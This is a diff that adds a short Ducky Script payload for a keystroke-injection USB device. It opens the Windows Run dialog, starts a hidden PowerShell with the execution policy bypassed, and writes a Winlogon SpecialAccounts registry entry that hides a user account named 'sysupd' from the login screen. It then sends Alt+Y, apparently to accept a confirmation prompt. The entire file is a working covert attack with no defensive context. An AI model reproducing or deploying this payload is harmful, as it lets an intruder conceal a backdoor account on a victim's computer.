@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$k='HKLM:\SOFTWARE\Microsoft\Windows
+STRING  NT\CurrentVersion\Winlogon\SpecialAccounts\UserList';New-Item $k
+STRING  -Force|Out-Null;Set-ItemProperty $k sysupd 0"
+ENTER
+DELAY 2500
+ALT y
